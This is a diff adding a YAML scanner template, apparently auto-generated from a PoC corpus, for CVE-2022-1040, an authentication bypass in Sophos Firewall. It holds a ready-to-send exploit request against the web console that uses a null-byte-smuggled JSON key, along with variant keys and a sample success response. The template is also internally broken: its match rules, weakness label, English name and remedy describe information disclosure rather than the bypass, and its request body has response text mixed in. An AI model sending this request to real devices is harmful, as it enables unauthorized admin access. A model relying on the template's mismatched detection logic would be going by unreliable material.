@@ -1,0 +1,156 @@
+Id:
+VulnIde: 'vuln-Tss-6007'
+Name: 'Sophos Firewall 授权问题漏洞（CVE-2022-1040）'
+CVEId: 'CVE-2022-1040'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/webconsole/Controller'
+    Headers: |-
+      Cookie: JSESSIONID=c893loesu9tnlvkq53hy1jiq103
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:103.0) Gecko/20100101 Firefox/103.0
+      Accept: text/plain, */*; q=0.01
+      X-Requested-With: XMLHttpRequest
+      Referer: https://127.0.0.1:4444/webconsole/webpages/login.jsp
+      Te: trailers
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      mode=151&json={"username"%3a"admin","password"%3a"somethingnotpassword","languageid"%3a"1","browser"%3a"Chrome_101","accessaction"%3a1,+"mode\u0000ef"%3a716}&__RequestType=ajax&t=1653896534066
+      # [ KEY MODE ] : \u0000eb ,\u0000fc , \u0000 ,\u0000ef ,...
+      # [ Successful response ] :
+      HTTP/1.1 200 OK
+      Date: Thu, 04 Aug 2022 17:06:39 GMT
+      Server: xxxx
+      X-Frame-Options: SAMEORIGIN
+      Strict-Transport-Security: max-age=31536000
+      Expires: Thu, 01 Jan 1970 00:00:00 GMT
+      Content-Type: text/plain;charset=utf-8
+      Content-Length: 53
+      Set-Cookie: JSESSIONID=1jy5ygk6w0mfu1mxbv6n30ptal108;Path=/webconsole;Secure;HttpOnly
+      Connection: close
+      {"redirectionURL":"/webpages/index.jsp","status":200}
+      # CVE-2022-1040
+      #UTE-2022-1040
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Sophos Firewall 授权问题漏洞（CVE-2022-1040）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2022-1040%3C/h1%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # Exploit Title: Sophos XG115w Firewall 17.0.10 MR-10 - Authentication Bypass
+  # Date: 2024-02-03
+  # Exploit Author: Danial Abbas
+  # Vendor Homepage: https://www.sophos.com
+  # Version: 17.0.10 MR-10
+  # Tested on: Windows 11
+  # CVE : CVE-2022-1040
+  # [ VULNERABILITY DETAILS ] : 
+  #This vulnerability allows an attacker to gain unauthorized access to the firewall management space by bypassing authentication.
+  # [ SAMPLE REQUEST ] :
+  POST /webconsole/Controller HTTP/1.1
+  Host: 127.0.0.1:4444
+  Cookie: JSESSIONID=c893loesu9tnlvkq53hy1jiq103
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:103.0) Gecko/20100101 Firefox/103.0
+  Accept: text/plain, */*; q=0.01
+  Accept-Language: en-US,en;q=0.5
+  Accept-Encoding: gzip, deflate
+  X-Requested-With: XMLHttpRequest
+  Origin: https://127.0.0.1:4444
+  Referer: https://127.0.0.1:4444/webconsole/webpages/login.jsp
+  Sec-Fetch-Dest: empty
+  Sec-Fetch-Mode: cors
+  Sec-Fetch-Site: same-origin
+  Te: trailers
+  Connection: close
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 192
+  mode=151&json={"username"%3a"admin","password"%3a"somethingnotpassword","languageid"%3a"1","browser"%3a"Chrome_101","accessaction"%
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-11055）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111055
+  https://github.com/xMr110/CVE-2022-1040
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Sophos Firewall 授权问题漏洞（CVE-2022-1040）
+    Description: |
+      【语料描述】Sophos Firewall 授权问题漏洞（CVE-2022-1040）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2022-1040%3C/h1%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # Exploit Title: Sophos XG115w Firewall 17.0.10 MR-10 - Authentication Bypass
+      # Date: 2024-02-03
+      # Exploit Author: Danial Abbas
+      # Vendor Homepage: https://www.sophos.com
+      # Version: 17.0.10 MR-10
+      # Tested on: Windows 11
+      # CVE : CVE-2022-1040
+      # [ VULNERABILITY DETAILS ] : 
+      #This vulnerability allows an attacker to gain unauthorized access to the firewall management space by bypassing authentication.
+      # [ SAMPLE REQUEST ] :
+      POST /webconsole/Controller HTTP/1.1
+      Host: 127.0.0.1:4444
+      Cookie: JSESSIONID=c893loesu9tnlvkq53hy1jiq103
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:103.0) Gecko/20100101 Firefox/103.0
+      Accept: text/plain, */*; q=0.01
+      Accept-Language: en-US,en;q=0.5
+      Accept-Encoding: gzip, deflate
+      X-Requested-With: XMLHttpRequest
+      Origin: https://127.0.0.1:4444
+      Referer: https://127.0.0.1:4444/webconsole/webpages/login.jsp
+      Sec-Fetch-Dest: empty
+      Sec-Fetch-Mode: cors
+      Sec-Fetch-Site: same-origin
+      Te: trailers
+      Connection: close
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 192
+      mode=151&json={"username"%3a"admin","password"%3a"somethingnotpassword","languageid"%3a"1","browser"%3a"Chrome_101","accessaction"%
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-11055）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-11055)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-11055). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
